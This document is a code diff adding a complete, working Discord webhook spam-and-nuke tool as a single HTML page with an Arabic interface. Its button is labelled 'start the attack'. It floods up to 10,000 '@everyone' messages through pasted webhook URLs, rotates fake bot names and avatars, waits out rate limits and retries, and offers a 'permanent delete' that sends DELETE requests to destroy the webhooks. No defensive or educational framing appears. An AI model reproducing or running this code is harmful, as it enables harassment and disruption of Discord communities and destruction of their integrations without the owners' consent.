@@ -1,0 +1,743 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Music Webhook Suite | Ultimate Edition</title>
+  <style>
+    @import url('https://fonts.googleapis.com/css2?family=Cairo:wght@400;700;900&family=JetBrains+Mono:wght@500&display=swap');
+
+    :root {
+      --primary: #ff0000;
+      --primary-glow: rgba(255, 0, 0, 0.4);
+      --bg: #030303;
+      --surface: #0a0a0a;
+      --surface-light: #151515;
+      --text: #ffffff;
+      --text-dim: #b0b0b0;
+      --success: #00ff66;
+      --error: #ff3333;
+      --warning: #ffcc00;
+    }
+
+    * {
+      box-sizing: border-box;
+    }
+
+    body {
+      margin: 0;
+      font-family: 'Cairo', sans-serif;
+      background: var(--bg);
+      color: var(--text);
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      min-height: 100vh;
+      padding: 20px;
+      overflow-x: hidden;
+    }
+
+    /* Animated Cyberpunk Background */
+    body::before {
+      content: '';
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background: linear-gradient(0deg, rgba(255, 0, 0, 0.03) 1px, transparent 1px),
+        linear-gradient(90deg, rgba(255, 0, 0, 0.03) 1px, transparent 1px);
+      background-size: 40px 40px;
+      z-index: -1;
+      animation: gridMove 20s linear infinite;
+    }
+
+    @keyframes gridMove {
+      from {
+        background-position: 0 0;
+      }
+
+      to {
+        background-position: 0 40px;
+      }
+    }
+
+    header {
+      text-align: center;
+      margin-bottom: 40px;
+      position: relative;
+    }
+
+    .logo-container {
+      position: relative;
+      display: inline-block;
+      margin-bottom: 15px;
+    }
+
+    .logo {
+      width: 120px;
+      height: 120px;
+      border-radius: 50%;
+      border: 3px solid var(--primary);
+      box-shadow: 0 0 30px var(--primary-glow);
+      background: var(--surface);
+      object-fit: cover;
+      transition: 0.5s;
+    }
+
+    .logo:hover {
+      transform: scale(1.05) rotate(5deg);
+      box-shadow: 0 0 50px var(--primary);
+    }
+
+    h1 {
+      font-size: 3rem;
+      font-weight: 900;
+      text-transform: uppercase;
+      margin: 0;
+      background: linear-gradient(180deg, #fff, #ff0000);
+      -webkit-background-clip: text;
+      background-clip: text;
+      -webkit-text-fill-color: transparent;
+      text-shadow: 0 0 20px var(--primary-glow);
+      letter-spacing: 2px;
+    }
+
+    /* Real-time Stats Dashboard */
+    .dashboard {
+      display: grid;
+      grid-template-columns: repeat(4, 1fr);
+      gap: 15px;
+      width: 100%;
+      max-width: 850px;
+      margin-bottom: 30px;
+    }
+
+    .stat-card {
+      background: var(--surface);
+      padding: 15px;
+      border-radius: 12px;
+      border: 1px solid var(--surface-light);
+      text-align: center;
+      transition: 0.3s;
+      border-bottom: 3px solid var(--primary);
+    }
+
+    .stat-card:hover {
+      transform: translateY(-5px);
+      background: var(--surface-light);
+    }
+
+    .stat-label {
+      font-size: 0.8rem;
+      color: var(--text-dim);
+      display: block;
+      margin-bottom: 5px;
+    }
+
+    .stat-value {
+      font-size: 1.5rem;
+      font-weight: 900;
+      color: var(--text);
+      font-family: 'JetBrains Mono', monospace;
+    }
+
+    main {
+      width: 100%;
+      max-width: 850px;
+      display: grid;
+      grid-template-columns: 1fr 350px;
+      gap: 25px;
+    }
+
+    .control-panel {
+      background: var(--surface);
+      padding: 30px;
+      border-radius: 20px;
+      border: 1px solid var(--surface-light);
+      box-shadow: 0 10px 40px rgba(0, 0, 0, 0.5);
+    }
+
+    .side-panel {
+      display: flex;
+      flex-direction: column;
+      gap: 20px;
+    }
+
+    .section-title {
+      font-size: 1.2rem;
+      font-weight: 700;
+      color: var(--primary);
+      margin-bottom: 20px;
+      display: flex;
+      align-items: center;
+      gap: 10px;
+    }
+
+    .section-title::after {
+      content: '';
+      flex: 1;
+      height: 1px;
+      background: linear-gradient(90deg, var(--primary), transparent);
+    }
+
+    label {
+      display: block;
+      margin-bottom: 8px;
+      font-weight: 700;
+      font-size: 0.9rem;
+      color: var(--text-dim);
+    }
+
+    input,
+    textarea,
+    select {
+      width: 100%;
+      padding: 12px 15px;
+      background: var(--bg);
+      border: 1px solid var(--surface-light);
+      border-radius: 8px;
+      color: #fff;
+      font-family: inherit;
+      font-size: 1rem;
+      margin-bottom: 20px;
+      transition: 0.3s;
+    }
+
+    input:focus,
+    textarea:focus {
+      outline: none;
+      border-color: var(--primary);
+      box-shadow: 0 0 10px var(--primary-glow);
+    }
+
+    .toggle-group {
+      display: flex;
+      gap: 10px;
+      margin-bottom: 20px;
+    }
+
+    .mode-btn {
+      flex: 1;
+      padding: 10px;
+      background: var(--surface-light);
+      border: 1px solid transparent;
+      border-radius: 8px;
+      cursor: pointer;
+      color: var(--text-dim);
+      font-weight: 700;
+      transition: 0.3s;
+    }
+
+    .mode-btn.active {
+      background: var(--primary-glow);
+      border-color: var(--primary);
+      color: #fff;
+    }
+
+    .btn-action {
+      padding: 15px;
+      font-size: 1.1rem;
+      font-weight: 900;
+      text-transform: uppercase;
+      border-radius: 12px;
+      border: none;
+      cursor: pointer;
+      transition: 0.3s;
+      width: 100%;
+      margin-bottom: 10px;
+    }
+
+    .btn-primary {
+      background: var(--primary);
+      color: #fff;
+      box-shadow: 0 0 20px var(--primary-glow);
+    }
+
+    .btn-primary:hover:not(:disabled) {
+      transform: translateY(-2px);
+      box-shadow: 0 0 35px var(--primary);
+    }
+
+    .btn-secondary {
+      background: var(--surface-light);
+      color: #fff;
+      border: 1px solid var(--primary);
+    }
+
+    .btn-secondary:hover:not(:disabled) {
+      background: var(--primary-glow);
+    }
+
+    .btn-danger {
+      background: #300;
+      color: #f33;
+      border: 1px solid #f33;
+    }
+
+    .btn-danger:hover:not(:disabled) {
+      background: #f33;
+      color: #fff;
+    }
+
+    #log-container {
+      background: #000;
+      border: 1px solid var(--surface-light);
+      border-radius: 15px;
+      padding: 15px;
+      height: 480px;
+      overflow-y: auto;
+      font-family: 'JetBrains Mono', monospace;
+      font-size: 12px;
+      position: relative;
+    }
+
+    #log-container::before {
+      content: 'SYSTEM LOG v4.0';
+      position: absolute;
+      top: 5px;
+      right: 10px;
+      font-size: 10px;
+      color: var(--primary);
+      opacity: 0.5;
+    }
+
+    .log-line {
+      margin-bottom: 4px;
+      display: flex;
+      gap: 8px;
+      line-height: 1.4;
+    }
+
+    .log-time {
+      color: #555;
+      white-space: nowrap;
+    }
+
+    .log-msg {
+      color: #00ff66;
+      word-break: break-all;
+    }
+
+    .log-error {
+      color: #ff3333;
+    }
+
+    .log-warn {
+      color: #ffcc00;
+    }
+
+    .log-info {
+      color: #00ccff;
+    }
+
+    /* Embed Controls */
+    #embed-fields {
+      display: none;
+    }
+
+    #embed-fields.active {
+      display: block;
+    }
+
+    ::-webkit-scrollbar {
+      width: 6px;
+    }
+
+    ::-webkit-scrollbar-track {
+      background: var(--bg);
+    }
+
+    ::-webkit-scrollbar-thumb {
+      background: var(--surface-light);
+      border-radius: 10px;
+    }
+
+    ::-webkit-scrollbar-thumb:hover {
+      background: var(--primary);
+    }
+
+    .webhook-row {
+      display: flex;
+      gap: 10px;
+      margin-bottom: 10px;
+      align-items: center;
+    }
+
+    .webhook-row input {
+      margin-bottom: 0;
+    }
+
+    .btn-add {
+      background: #111;
+      border: 1px dashed var(--primary);
+      color: var(--primary);
+      padding: 8px;
+      font-size: 0.8rem;
+      cursor: pointer;
+      border-radius: 8px;
+      margin-bottom: 20px;
+      width: 100%;
+      transition: 0.3s;
+    }
+
+    .btn-add:hover {
+      background: var(--primary-glow);
+      color: #fff;
+    }
+
+    .btn-remove {
+      background: #300;
+      color: #f33;
+      border: 1px solid #f33;
+      width: 40px;
+      height: 48px;
+      border-radius: 8px;
+      cursor: pointer;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-weight: 900;
+      flex-shrink: 0;
+    }
+
+    @media (max-width: 850px) {
+      main {
+        grid-template-columns: 1fr;
+      }
+
+      .dashboard {
+        grid-template-columns: repeat(2, 1fr);
+      }
+
+      h1 {
+        font-size: 2rem;
+      }
+    }
+  </style>
+</head>
+
+<body>
+
+  <header>
+    <div class="logo-container">
+      <img src="https://d.top4top.io/p_36515jzxf1.jpg" alt="Music" class="logo"
+        onerror="this.src='https://cdn-icons-png.flaticon.com/512/3135/3135715.png'">
+    </div>
+    <h1>Music Webhook Suite</h1>
+    <p style="color: var(--primary); font-weight: 700; margin: 0; letter-spacing: 3px;"></p>
+  </header>
+
+  <div class="dashboard">
+    <div class="stat-card">
+      <span class="stat-label">إجمالي المرسل</span>
+      <span class="stat-value" id="stats-total">0</span>
+    </div>
+    <div class="stat-card">
+      <span class="stat-label">السرعة (رسالة/ث)</span>
+      <span class="stat-value" id="stats-speed">0</span>
+    </div>
+    <div class="stat-card" style="border-color: var(--warning);">
+      <span class="stat-label">تخطى الحظر</span>
+      <span class="stat-value" id="stats-bypass">0</span>
+    </div>
+    <div class="stat-card" style="border-color: var(--success);">
+      <span class="stat-label">الحالة</span>
+      <span class="stat-value" id="stats-status">IDLE</span>
+    </div>
+  </div>
+
+  <main>
+    <div class="control-panel">
+      <div class="section-title">إعدادات الهجوم</div>
+
+      <label>روابط الويب هوك</label>
+      <div id="webhook-container">
+        <div class="webhook-row">
+          <input type="text" class="webhook-url" placeholder="https://discord.com/api/webhooks/...">
+        </div>
+      </div>
+      <button class="btn-add" id="add-webhook-btn">+ إضافة ويب هوك جديد</button>
+
+      <div class="toggle-group">
+        <button class="mode-btn active" id="mode-simple">رسالة نصية</button>
+        <button class="mode-btn" id="mode-embed">إمبيد (Embed)</button>
+      </div>
+
+      <div id="simple-fields">
+        <label>نص الرسالة</label>
+        <textarea id="msg-content" rows="4" placeholder="اكتب رسالتك هنا...">@everyone</textarea>
+      </div>
+
+      <div id="embed-fields">
+        <label>عنوان الإمبيد</label>
+        <input type="text" id="emb-title" placeholder="عنوان ملفت...">
+        <label>وصف الإمبيد</label>
+        <textarea id="emb-desc" rows="3" placeholder="محتوى الإمبيد..."></textarea>
+        <label>لون الجانب (Hex)</label>
+        <input type="color" id="emb-color" value="#ff0000" style="height: 50px; padding: 5px;">
+      </div>
+
+      <div class="section-title">خيارات متقدمة</div>
+
+      <div style="display: grid; grid-template-columns: 1fr 1fr; gap: 15px;">
+        <div>
+          <label>اسم البوت</label>
+          <input type="text" id="bot-name" value="Music on top">
+        </div>
+        <div>
+          <label>رابط الصورة (Avatar)</label>
+          <input type="text" id="avatarUrl" value="https://d.top4top.io/p_36515jzxf1.jpg">
+        </div>
+      </div>
+
+      <div style="display: grid; grid-template-columns: 1fr; gap: 15px;">
+        <div>
+          <label>الكمية (حتى 10k)</label>
+          <input type="number" id="bot-count" value="1" min="1" max="10000">
+        </div>
+      </div>
+
+      <label>وضع الفوضى (Chaos Mode)</label>
+      <select id="chaos-mode">
+        <option value="off">معطل</option>
+        <option value="on">تغيير الاسم والهوية تلقائياً مع كل رسالة</option>
+      </select>
+
+      <button class="btn-action btn-primary" id="start-btn">بـدأ الهـجـوم</button>
+      <button class="btn-action btn-danger" id="stop-btn" disabled>إيقاف فوري</button>
+    </div>
+
+    <div class="side-panel">
+      <div class="section-title">نظام التحكم</div>
+      <button class="btn-action btn-secondary" id="check-btn">فحص الويب هوك</button>
+      <button class="btn-action btn-danger" id="delete-btn">حذف نهائي من الديسكورد</button>
+
+      <div class="section-title">سجل العمليات المباشر</div>
+      <div id="log-container"></div>
+    </div>
+  </main>
+
+  <script>
+    const state = {
+      running: false,
+      totalSent: 0,
+      rateLimits: 0,
+      startTime: null,
+      mode: 'simple'
+    };
+
+    const selectors = {
+      log: document.getElementById('log-container'),
+      startBtn: document.getElementById('start-btn'),
+      stopBtn: document.getElementById('stop-btn'),
+      statsTotal: document.getElementById('stats-total'),
+      statsSpeed: document.getElementById('stats-speed'),
+      statsBypass: document.getElementById('stats-bypass'),
+      statsStatus: document.getElementById('stats-status'),
+      webhookContainer: document.getElementById('webhook-container'),
+      addBtn: document.getElementById('add-webhook-btn'),
+      modeSimple: document.getElementById('mode-simple'),
+      modeEmbed: document.getElementById('mode-embed'),
+      simpleGroup: document.getElementById('simple-fields'),
+      embedGroup: document.getElementById('embed-fields')
+    };
+
+    function log(msg, type = 'success') {
+      const line = document.createElement('div');
+      line.className = 'log-line';
+      const time = new Date().toLocaleTimeString('en-GB', { hour12: false });
+      line.innerHTML = `<span class="log-time">[${time}]</span><span class="log-msg log-${type}">${msg}</span>`;
+      selectors.log.prepend(line);
+      if (selectors.log.children.length > 500) selectors.log.lastChild.remove();
+    }
+
+    function getUrls() {
+      return Array.from(document.querySelectorAll('.webhook-url'))
+        .map(input => input.value.trim())
+        .filter(val => val.startsWith('http'));
+    }
+
+    selectors.addBtn.onclick = () => {
+      const row = document.createElement('div');
+      row.className = 'webhook-row';
+      row.innerHTML = `
+        <input type="text" class="webhook-url" placeholder="https://discord.com/api/webhooks/...">
+        <button class="btn-remove">&times;</button>
+      `;
+      row.querySelector('.btn-remove').onclick = () => row.remove();
+      selectors.webhookContainer.appendChild(row);
+      log('تمت إضافة حقل ويب هوك جديد', 'info');
+    };
+
+    function updateStats() {
+      selectors.statsTotal.textContent = state.totalSent;
+      selectors.statsBypass.textContent = state.rateLimits;
+      if (state.running && state.startTime) {
+        const elapsed = (Date.now() - state.startTime) / 1000;
+        const speed = (state.totalSent / elapsed).toFixed(1);
+        selectors.statsSpeed.textContent = speed;
+      } else {
+        selectors.statsSpeed.textContent = '0';
+      }
+    }
+
+    // Toggle Modes
+    selectors.modeSimple.onclick = () => {
+      state.mode = 'simple';
+      selectors.modeSimple.classList.add('active');
+      selectors.modeEmbed.classList.remove('active');
+      selectors.simpleGroup.style.display = 'block';
+      selectors.embedGroup.style.display = 'none';
+      log('تم التبديل إلى وضع الرسالة النصية', 'info');
+    };
+
+    selectors.modeEmbed.onclick = () => {
+      state.mode = 'embed';
+      selectors.modeEmbed.classList.add('active');
+      selectors.modeSimple.classList.remove('active');
+      selectors.simpleGroup.style.display = 'none';
+      selectors.embedGroup.style.display = 'block';
+      log('تم التبديل إلى وضع الإمبيد الاحترافي', 'info');
+    };
+
+    async function checkUrl(silent = false) {
+      const urls = getUrls();
+      if (urls.length === 0) { if (!silent) log('يرجى وضع روابط ويب هوك صالحة!', 'error'); return false; }
+
+      let allValid = true;
+      for (const url of urls) {
+        try {
+          const res = await fetch(url);
+          if (res.ok) {
+            const data = await res.json();
+            if (!silent) log(`الويب هوك صالح | الاسم: ${data.name} | السيرفر: ${data.guild_id}`, 'success');
+          } else {
+            if (!silent) log(`ويب هوك غير صالح: ${url.substring(0, 30)}...`, 'error');
+            allValid = false;
+          }
+        } catch (e) {
+          if (!silent) log(`خطأ في الاتصال بالديسكورد للرابط: ${url.substring(0, 30)}...`, 'error');
+          allValid = false;
+        }
+      }
+      return allValid;
+    }
+
+    async function deleteUrl() {
+      const urls = getUrls();
+      if (urls.length === 0) return log('ضع الروابط أولاً!', 'error');
+      if (!confirm(`سيتم حذف ${urls.length} ويب هوك نهائياً. هل أنت متأكد؟`)) return;
+
+      for (const url of urls) {
+        log(`جاري إرسال طلب التدمير لـ: ${url.substring(0, 30)}...`, 'warn');
+        try {
+          const res = await fetch(url, { method: 'DELETE' });
+          if (res.status === 204) {
+            log('تـم الحذف الـنهائي بنجاح!', 'success');
+          } else {
+            log('فشل الحذف أو محذوف مسبقاً.', 'error');
+          }
+        } catch (e) { log('خطأ تقني في الحذف.', 'error'); }
+      }
+    }
+
+    const randomNames = ["Music Chaos", "Ghost Music", "Red Death", "System Failure", "Music Overlord", "Cyborg Root"];
+    const randomAvatars = [
+      "https://d.top4top.io/p_36515jzxf1.jpg",
+      "https://cdn-icons-png.flaticon.com/512/3135/3135715.png",
+      "https://cdn-icons-png.flaticon.com/512/2111/2111370.png"
+    ];
+
+    async function runAttack() {
+      const urls = getUrls();
+      const count = parseInt(document.getElementById('bot-count').value);
+      const isChaos = document.getElementById('chaos-mode').value === 'on';
+
+      if (urls.length === 0) return log('توقف: لا توجد روابط ويب هوك صالحة!', 'error');
+      if (!await checkUrl(true)) log('تحذير: بعض الروابط قد لا تعمل، جاري المحاولة على أي حال...', 'warn');
+
+      state.running = true;
+      state.totalSent = 0;
+      state.rateLimits = 0;
+      state.startTime = Date.now();
+
+      selectors.startBtn.disabled = true;
+      selectors.stopBtn.disabled = false;
+      selectors.statsStatus.textContent = 'HELLFIRE';
+      selectors.statsStatus.style.color = 'var(--primary)';
+
+      log(`بدأ هجوم Music المكثف | الأهداف: ${urls.length} ويب هوك | العدد: ${count} رسالة`, 'info');
+
+      for (let i = 1; i <= count && state.running; i++) {
+        // Distribute load across URLs
+        const url = urls[(i - 1) % urls.length];
+
+        const payload = {
+          username: isChaos ? randomNames[Math.floor(Math.random() * randomNames.length)] : document.getElementById('bot-name').value,
+          avatar_url: isChaos ? randomAvatars[Math.floor(Math.random() * randomAvatars.length)] : document.getElementById('avatarUrl')?.value
+        };
+
+        if (state.mode === 'simple') {
+          payload.content = document.getElementById('msg-content').value;
+        } else {
+          payload.embeds = [{
+            title: document.getElementById('emb-title').value,
+            description: document.getElementById('emb-desc').value,
+            color: parseInt(document.getElementById('emb-color').value.replace('#', ''), 16)
+          }];
+        }
+
+        try {
+          const res = await fetch(url, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(payload)
+          });
+
+          if (res.status === 204 || res.status === 200) {
+            state.totalSent++;
+            log(`تم تسليم الشحنة [${i}] عبر ويب هوك [${(i - 1) % urls.length + 1}]`);
+          } else if (res.status === 429) {
+            const data = await res.json();
+            state.rateLimits++;
+            log(`Rate Limit على ويب هوك [${(i - 1) % urls.length + 1}]! انتظار ${data.retry_after} ثانية...`, 'warn');
+            await new Promise(r => setTimeout(r, (data.retry_after * 1000) + 100));
+            i--; // Retry
+          } else {
+            log(`خطأ في ويب هوك [${(i - 1) % urls.length + 1}]: ${res.status}`, 'error');
+          }
+        } catch (e) {
+          log(`خطأ شبكة مع ويب هوك [${(i - 1) % urls.length + 1}]`, 'warn');
+          await new Promise(r => setTimeout(r, 1000));
+          i--;
+        }
+
+        updateStats();
+        // Constant delay to prevent browser locking, but fast enough
+        await new Promise(r => setTimeout(r, Math.max(10, 50 / urls.length)));
+      }
+
+      state.running = false;
+      selectors.startBtn.disabled = false;
+      selectors.stopBtn.disabled = true;
+      selectors.statsStatus.textContent = 'DONE';
+      selectors.statsStatus.style.color = 'var(--success)';
+      log('--- اكتملت العملية العالمية بنجاح 100% ---', 'success');
+    }
+
+    document.getElementById('check-btn').onclick = () => checkUrl();
+    document.getElementById('delete-btn').onclick = deleteUrl;
+    selectors.startBtn.onclick = runAttack;
+    selectors.stopBtn.onclick = () => {
+      state.running = false;
+      log('تم إيقاف الهجوم يدوياً!', 'warn');
+    };
+
+    // Stats loop
+    setInterval(updateStats, 500);
+  </script>
+</body>
+
+</html>
